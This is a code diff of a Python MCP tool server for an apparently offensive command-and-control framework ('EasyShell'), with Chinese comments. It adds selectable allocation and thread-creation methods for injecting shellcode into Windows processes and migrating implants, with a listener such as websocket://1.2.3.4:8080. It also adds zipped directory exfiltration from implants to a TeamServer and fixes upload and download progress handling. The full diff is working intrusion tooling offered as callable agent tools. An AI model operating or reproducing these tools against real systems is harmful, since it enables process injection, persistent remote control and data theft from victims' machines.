@@ -1170,12 +1170,13 @@ async def easyshell_upload_file(uid: str, local_path: str, remote_path: str) -> 
     if not p.is_file():
         return f"本地文件不存在: {local_path}"
     content = p.read_bytes()
-    # uploadPath 传目录：服务端 target 归一化会在缺失文件名时补上，传完整路径同样兼容；
-    # 传目录可以避开「旧服务端目录/文件名/文件名」的重复拼接。
-    # 同时兼容 Windows 反斜杠和 POSIX 斜杠；否则反斜杠完整路径会被当成目录名
-    # 拼成「文件/文件名」，上传任务一直等不到回执。
-    _sep = max(remote_path.rfind("/"), remote_path.rfind("\\"))
-    parent = remote_path[:_sep] if _sep > 0 else remote_path
+    # uploadPath 传父目录，fileName 显式放 query。multipart 的本地文件名未必等于
+    # remote_path 的 basename；只传父目录会让服务端用本地文件名落盘，悄悄忽略远端重命名。
+    # totalBytes 让直传任务从第一片起就有真实进度，而不是 fileSize=-1B / uploadPart=0。
+    _remote = remote_path.strip().rstrip("/\\")
+    _sep = max(_remote.rfind("/"), _remote.rfind("\\"))
+    parent = _remote[:_sep] if _sep > 0 else _remote
+    remote_name = _remote[_sep + 1 :] if _sep >= 0 and _remote[_sep + 1 :] else p.name
     try:
         resp = await api.upload_multipart(
             "client/file/upload",
@@ -1183,6 +1184,7 @@ async def easyshell_upload_file(uid: str, local_path: str, remote_path: str) -> 
             file_field="file",
             file_content=content,
             filename=p.name,
+            params={"fileName": remote_name, "totalBytes": str(len(content))},
             timeout=600,
         )
     except Exception as e:  # noqa: BLE001 - 502/409 这类 HTTP 异常必须原样上抛，别当成成功
@@ -2168,6 +2170,8 @@ async def easyshell_inject_process(
     pid: str,
     arch: str = "x64",
     listener: str = "",
+    allocator: str = "virtualalloc",
+    execute: str = "rtlcreateuserthread",
 ) -> str:
     """向目标进程注入 shellcode（Windows）。
 
@@ -2176,14 +2180,16 @@ async def easyshell_inject_process(
         pid: 目标 PID
         arch: x64 | x86
         listener: 监听器连接串，如 websocket://1.2.3.4:8080
+        allocator: virtualalloc（当前 PEMAP 大载荷已验证）| ntmapview
+        execute: rtlcreateuserthread（默认）| auto | createremotethread | apc
     """
     api = _get_api()
     resp = await api.post("client/pid/inject", json_body={
         "uid": uid.strip(), "pid": str(pid), "arch": arch,
-        "listener": listener, "allocator": "", "execute": "",
+        "listener": listener, "allocator": allocator, "execute": execute,
     })
     if _ok(resp):
-        return f"已下发注入 PID={pid}"
+        return f"已下发注入 PID={pid}（allocator={allocator}, execute={execute}）；用 easyshell_list_clients 复核新会话"
     return f"失败: {resp.get('error') or _err(resp)}"
 
 
@@ -2193,6 +2199,8 @@ async def easyshell_migrate_process(
     pid: str,
     arch: str = "x64",
     listener: str = "",
+    allocator: str = "virtualalloc",
+    execute: str = "rtlcreateuserthread",
 ) -> str:
     """迁移植入体到目标进程（Windows）。
 
@@ -2201,11 +2209,13 @@ async def easyshell_migrate_process(
         pid: 目标 PID
         arch: x64 | x86
         listener: 监听器连接串
+        allocator: virtualalloc（默认）| ntmapview
+        execute: rtlcreateuserthread（默认）| auto | createremotethread | apc
     """
     api = _get_api()
     resp = await api.post("client/pid/migrate", json_body={
         "uid": uid.strip(), "pid": str(pid), "arch": arch,
-        "listener": listener, "allocator": "", "execute": "",
+        "listener": listener, "allocator": allocator, "execute": execute,
     })
     if _ok(resp):
         return f"已下发迁移 PID={pid}"
@@ -2217,19 +2227,21 @@ async def easyshell_migrate_process(
 # ============================================================
 
 @mcp.tool()
-async def easyshell_request_download(uid: str, remote_path: str) -> str:
+async def easyshell_request_download(uid: str, remote_path: str, is_dir: bool = False) -> str:
     """请求从植入体下载文件到 TeamServer（异步，需轮询进度）。
 
     Args:
         uid: 植入体 UID
         remote_path: 植入体上的完整文件路径
+        is_dir: 为 True 时将该目录打包成 ZIP 后下载（任务行 filePath 仍是目录路径）
     """
     api = _get_api()
     resp = await api.post("client/file/download", json_body={
-        "uid": uid.strip(), "filePath": remote_path,
+        "uid": uid.strip(), "filePath": remote_path, "isDir": bool(is_dir),
     })
     if _ok(resp):
-        return f"已下发下载: {remote_path}。用 easyshell_list_downloads 查看进度"
+        kind = "文件夹打包" if is_dir else "文件"
+        return f"已下发{kind}下载: {remote_path}。用 easyshell_list_downloads 查看进度"
     return f"失败: {_err(resp)}"
 
 
@@ -2250,15 +2262,23 @@ async def easyshell_list_downloads(uid: str = "") -> str:
         return "无下载任务"
     lines = ["UID | 路径 | 状态 | 进度", "-" * 80]
     for d in items[:30]:
-        size = d.get("FileSize") or 0
-        done = d.get("DownloadedSize") or 0
-        pct = f"{done}/{size}" if size else str(d.get("DownloadState", "?"))
+        # /client/downloads/info 现在返回 camelCase（uid/filePath/fileSizeBytes/
+        # downloadedSizeBytes/downloadState）。旧版这里读 PascalCase，现场所有行都变成
+        # `? | ? | ?`；保留 PascalCase 仅作旧服务端兼容。
+        size = int(d.get("fileSizeBytes") or d.get("FileSize") or 0)
+        done = int(d.get("downloadedSizeBytes") or d.get("DownloadedSize") or 0)
+        state = str(d.get("downloadState") or d.get("DownloadState") or d.get("queueState") or "?")
+        if size > 0:
+            part = min(100, done * 100 // size)
+            pct = f"{done}/{size} ({part}%)"
+        else:
+            pct = f"{done}/{size}" if done or size else state
         lines.append(
-            "  %-8s | %-30s | %-10s | %s"
+            "  %-8s | %s | %-10s | %s"
             % (
-                str(d.get("Uid", "?"))[:8],
-                str(d.get("FilePath", "?"))[:30],
-                str(d.get("DownloadState", d.get("QueueState", "?")))[:10],
+                str(d.get("uid") or d.get("Uid") or "?")[:8],
+                str(d.get("filePath") or d.get("FilePath") or "?"),
+                state[:10],
                 pct,
             )
         )
